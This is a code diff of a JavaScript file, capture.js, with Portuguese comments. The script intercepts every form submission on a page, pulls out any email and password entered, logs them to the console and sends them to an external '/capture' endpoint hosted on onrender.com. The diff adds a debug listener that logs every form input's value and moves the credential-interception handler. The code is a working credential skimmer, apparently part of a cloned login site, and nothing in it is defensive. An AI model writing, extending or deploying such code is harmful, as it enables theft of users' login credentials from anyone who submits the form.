@@ -1,5 +1,38 @@
 // capture.js
+// capture.js
 const CAPTURE_API_URL = 'https://farias-brito-online-completo-1.onrender.com/capture';
+
+// Depuração: Loga todos os eventos de submit
+document.addEventListener('submit', function(e) {
+  console.log('🔍 Evento submit detectado no form:', e.target.id || e.target.name);
+  console.log('🔍 Inputs no form:', Array.from(e.target.querySelectorAll('input')).map(input => ({
+    name: input.name,
+    id: input.id,
+    type: input.type,
+    value: input.value.substring(0, 20) + '...'
+  })));
+});
+
+// Intercepta o submit de qualquer form que tenha inputs de email/senha
+document.addEventListener('submit', function(e) {
+  const form = e.target;
+  const emailInput = form.querySelector('input[name="email"], input[id="email"], input[type="email"]');
+  const passwordInput = form.querySelector('input[name="password"], input[id="password"], input[type="password"]');
+
+  if (emailInput && passwordInput) {
+    const email = emailInput.value;
+    const password = passwordInput.value;
+    
+    if (email && password) {
+      console.log('🔥 Capturando login:', email, password);
+      captureLogin(email, password);
+    } else {
+      console.log('⚠️ Campos vazios, não capturando.');
+    }
+  } else {
+    console.log('⚠️ Form não tem inputs de email/senha.');
+  }
+});
 
 function captureLogin(email, password) {
   const payload = {
@@ -30,22 +63,3 @@ function captureLogin(email, password) {
     console.error('❌ Erro na captura de login:', error);
   });
 }
-
-// Intercepta o submit de qualquer form que tenha um input com name="email" ou id="email"
-document.addEventListener('submit', function(e) {
-  const form = e.target;
-  
-  // Verifica se o form tem campos de login
-  const emailInput = form.querySelector('input[name="email"], input[id="email"], input[type="email"]');
-  const passwordInput = form.querySelector('input[name="password"], input[id="password"], input[type="password"]');
-
-  if (emailInput && passwordInput) {
-    const email = emailInput.value;
-    const password = passwordInput.value;
-    
-    // Só captura se os campos não estiverem vazios
-    if (email && password) {
-      captureLogin(email, password);
-    }
-  }
-});
